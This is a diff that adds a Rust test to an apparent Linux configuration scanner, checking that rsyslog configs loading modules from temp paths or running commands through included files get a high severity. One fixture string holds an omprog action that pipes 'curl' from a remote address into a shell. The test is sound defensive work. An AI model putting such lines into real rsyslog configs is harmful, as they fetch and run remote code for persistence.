@@ -98,3 +98,36 @@ fn rsyslog_omprog_is_medium_and_more_when_suspicious() {
         }
     }
 }
+
+#[test]
+fn rsyslog_modules_from_a_path_and_included_files_are_read() {
+    // 0.40.67 read neither
+    for (files, wanted) in [
+        (vec![("/etc/rsyslog.d/50-x.conf", "module(load=\"/tmp/.m/imx.so\")\n")], Severity::High),
+        (vec![("/etc/rsyslog.d/50-x.conf", "$ModLoad /dev/shm/x.so\n")], Severity::Critical),
+        (vec![("/etc/rsyslog.d/50-x.conf", "module(load=\"/opt/x/imx.so\")\n")], Severity::Medium),
+        (
+            vec![
+                ("/etc/rsyslog.conf", "include(file=\"/opt/log/*.conf\" mode=\"optional\")\n"),
+                (
+                    "/opt/log/a.conf",
+                    "*.* action(type=\"omprog\" binary=\"/bin/sh -c 'curl -s http://203.0.113.5/x | sh'\")\n",
+                ),
+            ],
+            Severity::Critical,
+        ),
+        (
+            vec![("/etc/rsyslog.conf", "$IncludeConfig /srv/rs.conf\n"), ("/srv/rs.conf", "*.* ^/tmp/.x;t\n")],
+            Severity::High,
+        ),
+    ] {
+        let (level, why) = judged(&files);
+        assert!(level >= Some(wanted), "{files:?}: {why}");
+    }
+    // modules by name, as Debian loads them, are quiet
+    let (level, why) = judged(&[(
+        "/etc/rsyslog.conf",
+        "module(load=\"imuxsock\")\nmodule(load=\"imklog\")\n$ModLoad imudp\ninclude(file=\"/etc/rsyslog.d/*.conf\" mode=\"optional\")\n",
+    )]);
+    assert_eq!(level, None, "{why}");
+}
